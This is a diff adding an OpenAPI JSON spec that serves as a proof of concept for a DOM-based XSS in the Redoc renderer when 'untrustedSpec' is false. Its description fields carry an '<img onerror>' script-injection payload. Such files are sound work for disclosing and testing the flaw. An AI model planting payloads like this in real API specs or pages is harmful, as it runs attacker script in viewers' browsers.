@@ -1,0 +1,17 @@
+{
+  "openapi": "3.0.0",
+  "info": {
+    "title": "PoC API",
+    "version": "1.0.0",
+    "description": "redoc untrustedSpec:false DOM XSS PoC.\n\n<img src=x onerror=alert(document.domain)>"
+  },
+  "paths": {
+    "/poc": {
+      "get": {
+        "summary": "poc",
+        "description": "<img src=x onerror=alert(document.domain)>",
+        "responses": { "200": { "description": "ok" } }
+      }
+    }
+  }
+}
